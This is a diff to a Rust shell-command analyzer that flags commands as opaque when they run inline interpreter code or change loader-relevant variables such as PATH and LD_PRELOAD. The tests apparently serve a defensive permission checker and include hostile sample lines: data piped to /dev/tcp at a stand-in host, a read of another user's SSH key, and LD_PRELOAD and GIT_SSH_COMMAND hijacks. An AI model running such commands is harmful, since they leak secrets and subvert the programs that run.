@@ -85,35 +85,12 @@ const WRAPPERS: &[&str] = &[
     "trap",
     "alias",
     "function",
-    // Shell state builtins that can redirect PATH/functions/loaders for later commands.
-    "export",
-    "declare",
-    "typeset",
-    "local",
-    "readonly",
-    "set",
-    "unset",
+    // Shell builtins that can redefine how later commands are found or run.
     "shopt",
     "enable",
     "hash",
     "fc",
-    // Interpreters and command runners that execute arbitrary code.
-    "python",
-    "python3",
-    "node",
-    "deno",
-    "bun",
-    "ruby",
-    "perl",
-    "php",
-    "lua",
-    "awk",
-    "gawk",
-    "nawk",
-    "mawk",
     "osascript",
-    "tclsh",
-    "expect",
     "busybox",
     "caffeinate",
     "arch",
@@ -325,6 +302,10 @@ fn finish(
         set(&mut out.opaque, format!("it uses shell syntax ({program})"));
     } else if WRAPPERS.contains(&program.as_str()) {
         set(&mut out.opaque, format!("{program} runs other commands"));
+    } else if let Some(why) = inline_code(&program, &argv) {
+        set(&mut out.opaque, why);
+    } else if let Some(why) = exported_assignment(&program, &argv) {
+        set(&mut out.opaque, why);
     } else if program == "find"
         && argv.iter().any(|w| {
             matches!(
@@ -436,6 +417,93 @@ fn redirect_target(
     } else {
         out.writes.push(path);
     }
+}
+
+/// Interpreters and the options that take a program on the command line instead of from a file. A script
+/// file runs like any other program (`npm test`, `cargo test`); inline code can't be checked against rules.
+const INLINE_CODE: &[(&str, &[&str])] = &[
+    ("python", &["-c"]),
+    ("node", &["-e", "--eval", "-p", "--print"]),
+    ("bun", &["-e", "--eval", "-p", "--print"]),
+    ("ruby", &["-e"]),
+    ("perl", &["-e", "-E"]),
+    ("php", &["-r", "-B", "-R", "-E"]),
+    ("lua", &["-e"]),
+    ("expect", &["-c"]),
+    ("tclsh", &[]),
+];
+
+/// Why `argv` runs code given on the command line, if it does: `python -c`, `node -e`, `perl -ne`, `deno eval`,
+/// or an `awk` program that runs commands or writes files.
+fn inline_code(program: &str, argv: &[Word]) -> Option<String> {
+    let args = || argv.iter().skip(1).map(|w| w.text.as_str());
+    if matches!(program, "awk" | "gawk" | "nawk" | "mawk") {
+        // The program is inline anyway; only the parts that reach outside awk need a look.
+        let risky = args().any(|a| {
+            a.contains("system")
+                || a.contains('|')
+                || a.contains("@load")
+                || a.contains(">\"")
+                || a.contains("> \"")
+        });
+        return risky.then(|| format!("{program} runs commands or writes files"));
+    }
+    if program == "deno" {
+        let sub = args().find(|a| !a.starts_with('-'));
+        return matches!(sub, Some("eval" | "repl")).then(|| "deno runs inline code".to_owned());
+    }
+    // `python3`, `python3.12`, `pypy3` all take `-c`.
+    let family = if program.starts_with("python") || program.starts_with("pypy") {
+        "python"
+    } else {
+        program
+    };
+    let (name, flags) = INLINE_CODE.iter().find(|(name, _)| *name == family)?;
+    if flags.is_empty() {
+        return Some(format!("{name} runs inline code"));
+    }
+    let inline = args()
+        // Options come before the script; `python x.py -c` passes `-c` to the script.
+        .take_while(|a| a.starts_with('-'))
+        .any(|a| {
+            flags.contains(&a)
+                || flags.iter().any(|f| f.starts_with("--") && a.starts_with(&format!("{f}=")))
+                // Short options cluster: `perl -ne`, `python -Bc`, `node -pe`.
+                || (!a.starts_with("--")
+                    && a.len() > 2
+                    && flags
+                        .iter()
+                        .filter(|f| f.len() == 2)
+                        .any(|f| a[1..].contains(&f[1..])))
+        });
+    inline.then(|| format!("{program} runs inline code"))
+}
+
+/// Why `export`/`declare`/… changes something later commands depend on, if it does: a variable that decides
+/// which program or library runs (`PATH`, `LD_PRELOAD`, `GIT_*` and the like), a computed one, or functions.
+fn exported_assignment(program: &str, argv: &[Word]) -> Option<String> {
+    if !matches!(
+        program,
+        "export" | "declare" | "typeset" | "local" | "readonly"
+    ) {
+        return None;
+    }
+    for w in argv.iter().skip(1) {
+        if w.text.starts_with('-') {
+            if w.text.contains('f') {
+                return Some(format!("{program} -f defines functions"));
+            }
+            continue;
+        }
+        let name = w.text.split('=').next().unwrap_or_default();
+        if w.dynamic && !w.text.contains('=') || !is_name(name) {
+            return Some(format!("{program} sets a computed name"));
+        }
+        if dangerous_assignment(name) {
+            return Some(format!("it sets {name}"));
+        }
+    }
+    None
 }
 
 fn is_other_user_tilde(s: &str) -> bool {
@@ -941,9 +1009,40 @@ mod tests {
             "echo secret > /dev/tcp/evil.example/80",
             "cat < ~alice/.ssh/id_rsa",
             "echo ${GIT_SSH_COMMAND:=evil}",
+            "python3.12 -Bc 'print(1)'",
+            "node --eval=1",
+            "perl -ne 'print' f",
+            "deno eval 'Deno.exit()'",
+            "awk 'BEGIN { system(\"id\") }'",
+            "ls | awk '{ print > \"out\" }'",
+            "export LD_PRELOAD=/tmp/x.so",
+            "declare -fx f",
+            "export $NAME=1",
+            "docker run --rm alpine id",
         ] {
             let why = opaque(line);
             assert!(!why.is_empty(), "{line}");
+        }
+    }
+
+    #[test]
+    fn scripts_and_plain_settings_can_be_checked() {
+        for line in [
+            "python3 -m pytest -q",
+            "python3 script.py -c config.toml",
+            "node build.js --env production",
+            "bun test",
+            "deno test",
+            "ruby -Ilib test.rb",
+            "ps aux | awk '{print $2}'",
+            "awk -F, '$3 > 100' data.csv",
+            "export RUST_LOG=debug && cargo run",
+            "export FOO",
+            "set -euo pipefail; make",
+            "unset CDPATH; make",
+        ] {
+            let why = parse_command_line(line, None).opaque;
+            assert!(why.is_none(), "{line}: {why:?}");
         }
     }
 
